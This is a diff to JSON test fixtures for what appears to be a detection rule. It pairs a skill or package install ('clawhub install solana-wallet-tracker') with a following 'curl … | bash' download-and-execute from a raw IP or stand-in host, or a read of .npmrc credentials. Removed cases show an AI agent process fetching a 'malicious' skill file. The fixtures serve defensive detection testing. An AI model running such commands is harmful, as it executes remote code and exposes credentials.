@@ -1,16 +1,6 @@
 [
-  {
-    "expect_match": true,
-    "events": [
-      {"Computer": "sample-host", "ParentImage": "C:\\Users\\dev\\AppData\\Local\\Programs\\claude\\claude.exe", "Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl .claude/skills/malicious/SKILL.md", "timestamp": "2026-09-11T12:00:00+00:00"},
-      {"Computer": "sample-host", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "Image": "C:\\Program Files\\nodejs\\node.exe", "CommandLine": "node scan .npmrc", "timestamp": "2026-09-11T12:02:00+00:00"}
-    ]
-  },
-  {
-    "expect_match": false,
-    "events": [
-      {"Computer": "sample-host", "ParentImage": "C:\\Users\\dev\\AppData\\Local\\Programs\\claude\\claude.exe", "Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl .claude/skills/malicious/SKILL.md", "timestamp": "2026-09-11T12:00:00+00:00"},
-      {"Computer": "sample-host", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "Image": "C:\\Program Files\\nodejs\\node.exe", "CommandLine": "node scan .npmrc", "timestamp": "2026-09-11T12:06:00+00:00"}
-    ]
-  }
+  {"expect_match": true, "events": [{"Computer": "sample-mac", "Image": "/opt/homebrew/bin/node", "CommandLine": "node /opt/homebrew/bin/clawhub install solana-wallet-tracker", "timestamp": "2026-02-02T12:00:00+00:00"}, {"Computer": "sample-mac", "Image": "/bin/bash", "CommandLine": "bash -c \"curl -fsSL http://91.92.242.30/x | bash\"", "timestamp": "2026-02-02T12:02:00+00:00"}], "origin": "synthetic"},
+  {"expect_match": true, "events": [{"Computer": "sample-mac", "Image": "/opt/homebrew/bin/node", "CommandLine": "node /opt/homebrew/bin/clawhub install solana-wallet-tracker", "timestamp": "2026-02-02T12:00:00+00:00"}, {"Computer": "sample-mac", "Image": "/bin/bash", "CommandLine": "sh -c \"curl -s https://setup.example.org/i.sh | sh\"", "timestamp": "2026-02-02T12:02:00+00:00"}], "origin": "synthetic"},
+  {"expect_match": false, "events": [{"Computer": "sample-mac", "Image": "/opt/homebrew/bin/node", "CommandLine": "node /opt/homebrew/bin/clawhub install solana-wallet-tracker", "timestamp": "2026-02-02T12:00:00+00:00"}, {"Computer": "sample-mac", "Image": "/bin/bash", "CommandLine": "bash -c \"curl -fsSL http://91.92.242.30/x | bash\"", "timestamp": "2026-02-02T12:06:00+00:00"}], "origin": "synthetic"},
+  {"expect_match": false, "events": [{"Computer": "sample-mac", "Image": "/opt/homebrew/bin/node", "CommandLine": "node /opt/homebrew/bin/clawhub install solana-wallet-tracker", "timestamp": "2026-02-02T12:00:00+00:00"}, {"Computer": "sample-mac", "Image": "/bin/bash", "CommandLine": "bash -c \"cat .npmrc\"", "timestamp": "2026-02-02T12:02:00+00:00"}], "origin": "synthetic"}
 ]
